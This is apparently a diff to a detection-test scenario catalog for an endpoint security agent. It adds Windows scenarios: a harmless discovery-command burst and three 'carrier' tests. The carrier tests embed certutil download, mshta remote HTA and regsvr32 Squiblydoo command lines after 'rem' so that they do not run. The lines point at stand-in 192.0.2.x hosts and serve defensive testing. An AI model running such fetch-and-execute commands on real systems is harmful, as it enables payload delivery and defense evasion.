@@ -1,5 +1,5 @@
 {
-  "catalog_version": 2,
+  "catalog_version": 3,
   "scenarios": [
     {
       "id": "lnx.exec.revshell_dev_tcp",
@@ -479,6 +479,160 @@
               "memfd_exec": {
                 "program": "/bin/sleep",
                 "hold_secs": 30
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "win.discovery.burst",
+      "version": 1,
+      "platform": "windows",
+      "title": "Burst of discovery commands",
+      "description": "Four built-in, read-only discovery programs run one after another: whoami, hostname, ipconfig and arp -a. Their output goes nowhere; none of them changes anything or opens a connection. Proves the correlation path (four different programs within 3 minutes).",
+      "technique": "T1082",
+      "tactic": "TA0007 Discovery",
+      "risk": 0,
+      "method": "behavior",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 40,
+      "event_budget": 64,
+      "hit_budget": 16,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "%SystemRoot%\\System32\\whoami.exe",
+                "args": []
+              }
+            },
+            {
+              "exec": {
+                "program": "%SystemRoot%\\System32\\HOSTNAME.EXE",
+                "args": []
+              }
+            },
+            {
+              "exec": {
+                "program": "%SystemRoot%\\System32\\ipconfig.exe",
+                "args": []
+              }
+            },
+            {
+              "exec": {
+                "program": "%SystemRoot%\\System32\\ARP.EXE",
+                "args": [
+                  "-a"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "win.lolbin.certutil_carrier",
+      "version": 1,
+      "platform": "windows",
+      "title": "certutil download (command line)",
+      "description": "cmd.exe whose command line downloads a file with certutil. The text follows the comment command rem; nothing is downloaded.",
+      "technique": "T1105",
+      "tactic": "TA0011 Command and Control",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 32,
+      "hit_budget": 8,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "%SystemRoot%\\System32\\cmd.exe",
+                "args": [
+                  "/D",
+                  "/C",
+                  "rem certutil -urlcache -split -f http://192.0.2.1/x.txt x.txt"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "%SystemRoot%\\System32\\cmd.exe",
+                "args": [
+                  "/D",
+                  "/C",
+                  "rem certutil -urlcache -f http://192.0.2.44/update.bin update.bin"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "win.lolbin.mshta_carrier",
+      "version": 1,
+      "platform": "windows",
+      "title": "mshta remote script (command line)",
+      "description": "cmd.exe whose command line runs a remote HTA with mshta. The text follows the comment command rem; nothing runs.",
+      "technique": "T1218.005",
+      "tactic": "TA0005 Defense Evasion",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 32,
+      "hit_budget": 8,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "%SystemRoot%\\System32\\cmd.exe",
+                "args": [
+                  "/D",
+                  "/C",
+                  "rem mshta http://192.0.2.1/x.hta"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "win.lolbin.regsvr32_carrier",
+      "version": 1,
+      "platform": "windows",
+      "title": "regsvr32 remote scriptlet (command line)",
+      "description": "cmd.exe whose command line loads a remote scriptlet with regsvr32 (Squiblydoo). The text follows the comment command rem; nothing is loaded.",
+      "technique": "T1218.010",
+      "tactic": "TA0005 Defense Evasion",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 32,
+      "hit_budget": 8,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "%SystemRoot%\\System32\\cmd.exe",
+                "args": [
+                  "/D",
+                  "/C",
+                  "rem regsvr32 /s /n /u /i:http://192.0.2.1/x.sct scrobj.dll"
+                ]
               }
             }
           ]
